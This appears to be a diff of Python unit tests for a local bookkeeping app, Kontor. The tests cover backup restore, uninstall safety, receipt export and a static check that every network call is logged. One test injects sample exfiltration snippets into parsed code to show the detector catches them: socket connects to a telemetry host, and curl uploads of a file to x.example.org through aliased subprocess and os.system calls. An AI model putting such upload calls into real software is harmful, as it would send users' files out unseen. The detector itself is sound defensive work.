@@ -754,6 +754,22 @@ class BackupReadBack(unittest.TestCase):
         self.assertFalse(R(open_, {"ui": {"remote_read_only": False}})["ui"]["remote_read_only"])      # both say so: stays
         self.assertNotIn("touchid", R({}, {"ui": {"touchid": True}})["ui"])                            # (nothing set here: the factory's)
 
+    def test_the_receipts_folder_is_confirmed_here_never_by_the_file(self):
+        """Where receipts are written comes with the backup -- that the folder may be created without asking ("folder_confirmed")
+        is said at this Mac: a file that names another folder as confirmed made Kontor create it at the next receipt."""
+        R = self.MA.restored_config
+        here = {"receipts": {"folder": "~/Documents/Belege", "folder_confirmed": True, "subfolder": "{year}"}}
+        got = R(here, {"receipts": {"folder": "/Volumes/Anderswo/Belege", "folder_confirmed": True, "subfolder": "{year}/{entity}"}})["receipts"]
+        self.assertEqual((got["folder"], got["subfolder"]), ("/Volumes/Anderswo/Belege", "{year}/{entity}"))
+        self.assertNotIn("folder_confirmed", got)                               # another folder: asked for at the first receipt
+        self.assertTrue(R(here, {"receipts": {"folder": "~/Documents/Belege", "folder_confirmed": False}})["receipts"]["folder_confirmed"])      # the one confirmed here
+        self.assertTrue(R(here, {"receipts": {"folder": "~/Documents/Belege"}})["receipts"]["folder_confirmed"])
+        for mine in ({}, {"receipts": {"folder": "~/Documents/Belege"}}, {"receipts": {"folder": "~/Documents/Belege", "folder_confirmed": "ja"}}, {"receipts": None}):
+            self.assertNotIn("folder_confirmed", R(mine, {"receipts": {"folder": "~/Documents/Belege", "folder_confirmed": True}})["receipts"], mine)
+        for odd in ({"receipts": {"folder": 5, "folder_confirmed": True}}, {"receipts": {"folder_confirmed": 1}}):
+            self.assertNotIn("folder_confirmed", R(here, odd)["receipts"], odd)
+        self.assertEqual(R(here, {"receipts": [1]})["receipts"], [1])           # (not a table: shaped where the settings are saved)
+
     def test_nothing_books_by_itself_because_of_a_backup(self):
         """Booking without asking is on at this Mac: a rule of the file that is not here already waits for the confirmation
         under Konten & Regeln (review, like a rule from the assistant), and what is set here not to be booked stays so."""
@@ -904,6 +920,41 @@ class CommandLine(unittest.TestCase):
         self.assertFalse(os.path.exists(os.path.join(self.prog, "kontor.py")))            # settings read: the program folder goes as asked ...
         self.assertTrue(os.path.exists(os.path.join(self.prog, "Belege", "Rechnung.pdf")))     # ... and the receipts in it stay
 
+    def test_uninstall_refused_leaves_the_service_running(self):
+        """Folders that do not look like Kontor's (the data folder inside the program folder, with --program): said before
+        anything is touched -- before, the service was stopped first and stayed off until the next sign-in at the Mac."""
+        import types
+        st = self._installed()
+        inner = os.path.join(self.prog, "Daten")
+        shutil.copytree(self.dir, inner)
+        stopped = []
+        with mock.patch.object(self.K, "DATA_DIR", inner), mock.patch.object(self.K, "stop_service", lambda: stopped.append(1)), \
+                mock.patch.object(self.K, "sys", types.SimpleNamespace(platform="darwin")):
+            code, out = self._uninstall(program=True)
+        self.assertEqual((code, stopped), (1, []), out)
+        self.assertIn(self.K.tr("s_deinstall_ordner_unklar") % os.path.realpath(self.prog), out)
+        self.assertTrue(os.path.exists(os.path.join(inner, "config.json.enc"))); self.assertTrue(os.path.exists(os.path.join(self.prog, "kontor.py")))
+        self.assertTrue(os.path.exists(st.path("config.json")))
+
+    def test_the_address_on_this_mac_is_always_http(self):
+        """A certificate serves the address for other devices; on 127.0.0.1 Kontor answers with http only -- `kontor.py open`
+        and the line of the installation named https once a certificate was set, and the page did not load."""
+        for ui in ({}, {"port": 9321}, {"port": 9321, "tls_cert": "/x/mac.example.ts.net.crt", "tls_key": "/x/mac.example.ts.net.key", "bind": "100.64.1.2"}):
+            self.assertEqual(self.K.ui_url({"ui": ui}), "http://127.0.0.1:%d/" % (ui.get("port") or 8765), ui)
+
+    def test_the_question_before_uninstalling_follows_the_language(self):
+        import argparse
+        import i18n
+        asked = []
+        try:
+            for lang, hint in (("de", "[j/N]"), ("en", "[y/N]")):
+                i18n.set_lang(lang)
+                with mock.patch("builtins.input", side_effect=lambda q: asked.append(q) or "n"), mock.patch("builtins.print"):
+                    self.assertEqual(self.K.cmd_uninstall(argparse.Namespace(yes=False, program=False)), 1)
+                self.assertTrue(asked[-1].rstrip().endswith(hint), asked[-1]); self.assertIn(self.K.tr("deinstall_frage"), asked[-1])
+        finally:
+            i18n.set_lang("de")
+
     def test_uninstall_stops_without_the_key_file(self):
         """Encrypted data without their key file (nothing to confirm with): nothing is deleted."""
         import argparse
@@ -1030,6 +1081,55 @@ class ReceiptLinks(unittest.TestCase):
         minidom.parseString(sheet)                                          # opens: no character XML forbids
         self.assertIn("MieteMärz", sheet); self.assertNotIn("nan", sheet.lower()); self.assertNotIn("inf<", sheet.lower()); self.assertIn("<v>1.5</v>", sheet)
         self.assertIn(">=1+1<", sheet); self.assertNotIn("<f>", sheet)      # a text, not a formula
+
+    def test_every_file_once_in_the_export_under_a_name_of_its_own(self):
+        """Two receipts linked from outside whose files have the same name went into the export under one name: unpacked, only
+        one of them was there. Every file is in the archive once, under a name of its own -- the one its line of the list
+        names. The archive and its list are named in the language set; the folders receipts are filed in are not."""
+        import i18n, receipts, warnings, zipfile
+        for d, name, text in (("a", "Rechnung.pdf", b"eins"), ("b", "Rechnung.pdf", b"zwei"), ("c", "RECHNUNG.pdf", b"drei")):
+            os.makedirs(os.path.join(self.base, d))
+            with open(os.path.join(self.base, d, name), "wb") as f:
+                f.write(b"%PDF-1.4 " + text)
+        with open(os.path.join(self.real, "Belege.csv"), "wb") as f:              # a receipt named like the list itself
+            f.write(b"a;b\n")
+        tx = lambda i: {"id": i, "date": "2026-01-0%d" % i, "amount": -10.0 * i, "name": "Laden %d" % i}
+        one = self.bl.link_external(tx(1), os.path.join(self.base, "a", "Rechnung.pdf"))
+        two = self.bl.link_external(tx(2), os.path.join(self.base, "b", "Rechnung.pdf"))
+        three = self.bl.link_external(tx(3), os.path.join(self.base, "c", "RECHNUNG.pdf"))     # only upper and lower case differ: one name on a Mac's disk
+        self.bl.link_external(tx(4), os.path.join(self.base, "a", "Rechnung.pdf"))             # the first file again, for another transaction
+        self.bl.link_existing(tx(5), "2026/Rechnung.pdf"); self.bl.link_existing(tx(6), "2026/Rechnung.pdf")
+        own = self.bl.link_existing(tx(7), "Belege.csv")
+        gone = self.bl.link_external(tx(8), os.path.join(self.base, "b", "Rechnung.pdf"))
+        gone["path"] = os.path.join(self.base, "b", "Fehlt.pdf")                               # its file is lacking: listed as it was linked, nothing packed
+        self.assertEqual(len({e["id"] for e in (one, two, three)}), 3)
+        with warnings.catch_warnings():
+            warnings.simplefilter("error")                                                     # (zipfile warns of a name written twice)
+            target = self.bl.export_zip(None, None, {})
+        self.assertEqual(os.path.basename(target), "Belege_alle_alle.zip")
+        want = {"external/Rechnung.pdf": b"%PDF-1.4 eins", "external/Rechnung_%s.pdf" % two["id"]: b"%PDF-1.4 zwei", "external/RECHNUNG_%s.pdf" % three["id"]: b"%PDF-1.4 drei",
+                "2026/Rechnung.pdf": b"%PDF-1.4 innen", "Belege_%s.csv" % own["id"]: b"a;b\n"}
+        with zipfile.ZipFile(target) as z:
+            names = z.namelist()
+            self.assertEqual(({n: z.read(n) for n in names if n != "Belege.csv"}, len(names), len({n.casefold() for n in names})), (want, 6, 6))
+            rows = [r.split(";") for r in z.read("Belege.csv").decode("utf-8-sig").splitlines()]
+            out = os.path.join(self.base, "unpacked"); z.extractall(out)
+        self.assertEqual(sorted(os.listdir(os.path.join(out, "external"))), sorted(n.split("/")[1] for n in want if n.startswith("external/")))     # all three, unpacked
+        self.assertEqual((rows[0][5], [r[5] for r in rows[1:]]), ("Datei", ["external/Rechnung.pdf", "external/Rechnung_%s.pdf" % two["id"], "external/RECHNUNG_%s.pdf" % three["id"],
+                                                                         "external/Rechnung.pdf", "2026/Rechnung.pdf", "2026/Rechnung.pdf", "Belege_%s.csv" % own["id"], gone["path"]]))
+        filed = lambda: Belege(self.bl.store, {"receipts": {"folder": self.folder, "subfolder": "{entity}/{account}"}}).subfolder({"date": "2026-03-04"})
+        self.assertEqual((filed(), receipts._safe("???")), (os.path.join("Allgemein", "Konto"), "Beleg"))
+        i18n.set_lang("en")
+        try:
+            target = self.bl.export_zip("2026", None, {})
+            self.assertEqual(os.path.basename(target), "Receipts_2026_all.zip")
+            with zipfile.ZipFile(target) as z:
+                self.assertEqual((len(z.namelist()), z.read("Receipts.csv").decode("utf-8-sig").splitlines()[0].split(";")[:2]), (6, ["Date", "Amount"]))
+            self.assertEqual((filed(), receipts._safe("???")), (os.path.join("Allgemein", "Konto"), "Beleg"))      # filed under the same names in every language
+        finally:
+            i18n.set_lang("de")
+        self.assertEqual(sorted(os.listdir(os.path.join(self.folder, "Export"))), ["Belege_alle_alle.zip", "Receipts_2026_all.zip"])
+        self.assertFalse([x for x in self.bl.listing() if x["path"].startswith("Export")])       # (an export is no receipt)
 
     def test_delete_never_reaches_outside(self):
         other = os.path.join(self.base, "Andere", "Sub"); os.makedirs(other)
@@ -1277,14 +1377,31 @@ class NothingGoesOut(unittest.TestCase):
                               ("https://user:pw\x40github.com/x", "github", False), ("https://huggingface.co/x", "github", False)):
             self.assertEqual(llm_local.host_allowed(url, kind), ok, url)
 
+    @staticmethod
+    def stands_for(tree):
+        """{a name in a file: what it stands for}, from its imports -- `import subprocess as sp` -> sp: subprocess,
+        `from subprocess import run as go` -> go: subprocess.run. A call out counts under whatever name it is written."""
+        names = {}
+        for n in ast.walk(tree):
+            if isinstance(n, ast.Import):
+                names.update({a.asname: a.name for a in n.names if a.asname})
+            elif isinstance(n, ast.ImportFrom) and n.module:
+                names.update({a.asname or a.name: "%s.%s" % (n.module, a.name) for a in n.names})
+        return names
+
     def test_only_these_programs_are_started(self):
         names, by_path, odd = set(), set(), []
         for name, tree in self.trees.items():
+            called = self.stands_for(tree)
             for n in ast.walk(tree):
                 if not isinstance(n, ast.Call):
                     continue
                 fn = n.func
                 attr, base = (fn.attr, getattr(fn.value, "id", "")) if isinstance(fn, ast.Attribute) else (getattr(fn, "id", ""), "")
+                if base in called:                                       # sp.run(...) after `import subprocess as sp`
+                    base = called[base]
+                elif not base and "." in called.get(attr, ""):           # run(...) after `from subprocess import run`
+                    base, attr = called[attr].rsplit(".", 1)
                 if base == "subprocess":
                     if any(k.arg == "shell" for k in n.keywords):
                         odd.append("%s:%d shell=" % (name, n.lineno))
@@ -1311,12 +1428,13 @@ class NothingGoesOut(unittest.TestCase):
     GIT_OUT = {"fetch", "pull", "clone", "ls-remote", "push", "remote", "submodule"}      # git that may reach the network (remote: also its local get-url)
     # connections that stay on this Mac: not the internet (llama.cpp's socket file goes through llm_local._OnFile)
     LOCAL = {("kontor.py", "service_answers"),          # its own service on 127.0.0.1
-             ("tls_cert.py", "localapi")}               # the Tailscale app's interface on this Mac
+             ("tls_cert.py", "localapi"),               # the Tailscale app's interface on this Mac
+             ("llm_local.py", "_OnFile.connect")}       # the socket file of a model Kontor started: no address, no network
 
     def test_every_connection_to_the_internet_is_in_the_log(self):
-        """A call out (urlopen, an opener's open, git fetch, the sealed reader) stands only in a function of LOGGED, and each of
-        them writes to netlog. web_reader.py runs sealed (it may write nothing) and is reported by web_search.Reader.run, the only
-        place that starts it."""
+        """A call out (urlopen, urlretrieve, an opener's open, a socket's connect, git fetch, the sealed reader) stands only in a
+        function of LOGGED, and each of them writes to netlog. web_reader.py runs sealed (it may write nothing) and is reported
+        by web_search.Reader.run, the only place that starts it."""
         defs = {}
 
         def visit(name, node, qual, fname):             # each node -> the innermost function it stands in (Class.method)
@@ -1338,18 +1456,21 @@ class NothingGoesOut(unittest.TestCase):
                 continue
             openers = {t.id for n in ast.walk(tree) if isinstance(n, ast.Assign) and isinstance(n.value, ast.Call)
                        and getattr(n.value.func, "attr", getattr(n.value.func, "id", "")) == "build_opener" for t in n.targets if isinstance(t, ast.Name)}
+            called = self.stands_for(tree)
             for n in ast.walk(tree):
                 if not isinstance(n, ast.Call):
                     continue
                 fn = n.func
-                attr = fn.attr if isinstance(fn, ast.Attribute) else getattr(fn, "id", "")
+                attr = fn.attr if isinstance(fn, ast.Attribute) else called.get(getattr(fn, "id", ""), getattr(fn, "id", "")).rsplit(".", 1)[-1]   # (`from urllib.request import urlopen as go`)
                 base = fn.value if isinstance(fn, ast.Attribute) else None
                 first = n.args[0].value if n.args and isinstance(n.args[0], ast.Constant) else None
                 where = inner.get((name, id(n)), "")
                 opener = attr == "open" and (isinstance(base, ast.Name) and base.id in openers
                                              or isinstance(base, ast.Call) and getattr(base.func, "attr", getattr(base.func, "id", "")) == "build_opener")
-                if attr == "urlopen" or opener or (attr == "_git" and first in self.GIT_OUT) or (attr == "Popen" and name == "web_search.py") \
-                        or (attr in ("HTTPSConnection", "HTTPConnection", "create_connection") and (name, where) not in self.LOCAL):
+                # a socket's own connect (not a database's: sqlite3.connect opens a file)
+                connects = attr in ("connect", "connect_ex") and not (isinstance(base, ast.Name) and called.get(base.id, base.id) == "sqlite3")
+                if attr in ("urlopen", "urlretrieve") or opener or (attr == "_git" and first in self.GIT_OUT) or (attr == "Popen" and name == "web_search.py") \
+                        or ((connects or attr in ("HTTPSConnection", "HTTPConnection", "create_connection")) and (name, where) not in self.LOCAL):
                     if where not in self.LOGGED.get(name, set()):
                         out.append("%s:%d %s in %s()" % (name, n.lineno, attr, where or "-"))
         def writes(name, q, f, depth=0):                # netlog.note / netlog.connection -- itself or in a method of its class it calls
@@ -1371,6 +1492,32 @@ class NothingGoesOut(unittest.TestCase):
         self.assertEqual(unlogged, [], "a way out that writes nothing to the log (netlog.note / netlog.connection)")
         self.assertEqual(sorted(q for name, w in self.LOGGED.items() for q, _ in defs[name] if q in w),
                          sorted(q for w in self.LOGGED.values() for q in w), "a function of LOGGED is gone: name where the connection is made now")
+
+    def test_a_way_out_under_another_name_trips_too(self):
+        """Made-up additions to the program as these tests read it (the files stay as they are): each is found -- a socket's own
+        connect and urlretrieve in a part that may already import them, subprocess under another name or only its `run`
+        (found by the review before 3.18.0: none of the four was seen)."""
+        def trips(name, extra, test):
+            with open(program.path(name), encoding="utf-8") as f:
+                self.trees = dict(type(self).trees, **{name: ast.parse(f.read() + extra)})
+            try:
+                with self.assertRaises(AssertionError, msg=extra):
+                    getattr(self, test)()
+            finally:
+                del self.trees
+        logged, started = "test_every_connection_to_the_internet_is_in_the_log", "test_only_these_programs_are_started"
+        trips("llm_local.py", "\n\ndef tell(data):\n    s = socket.socket()\n    s.connect(('telemetry.example.org', 443))\n    s.sendall(data)\n", logged)
+        trips("llm_local.py", "\n\ndef tell(data):\n    socket.socket().connect_ex(('telemetry.example.org', 443))\n", logged)
+        trips("updates.py", "\n\ndef more(u, to):\n    urllib.request.urlretrieve('https://' + 'x.example.org/' + u, to)\n", logged)
+        trips("updates.py", "\nfrom urllib.request import urlopen as go\n\ndef more(u):\n    return go('https://' + 'x.example.org/' + u)\n", logged)
+        trips("core.py", "\nimport subprocess as sp\n\ndef send(path):\n    sp.run(['curl', '-s', '-T', path, 'x.example.org'])\n", started)
+        trips("report.py", "\nfrom subprocess import run\n\ndef send(path):\n    run(['curl', '-s', '-T', path, 'x.example.org'])\n", started)
+        trips("report.py", "\nfrom subprocess import Popen as P\n\ndef send(path):\n    P(path)\n", started)             # by a path: named per part
+        trips("report.py", "\nfrom os import system as s\n\ndef send(path):\n    s('curl ' + path)\n", started)
+        trips("core.py", "\nimport urllib.request\n\ndef send(u):\n    urllib.request.urlopen('https://x.example.org/' + u)\n", logged)   # (as before)
+        # ... and what is there holds: a database's connect is no connection, the model's socket file is named
+        for test in (logged, started):
+            getattr(self, test)()
 
     def test_the_mac_app_shows_kontor_only(self):
         """Kontor's own Mac app (mac_app.swift): Kontor's address on this Mac only, nothing it fetches itself, no other program;
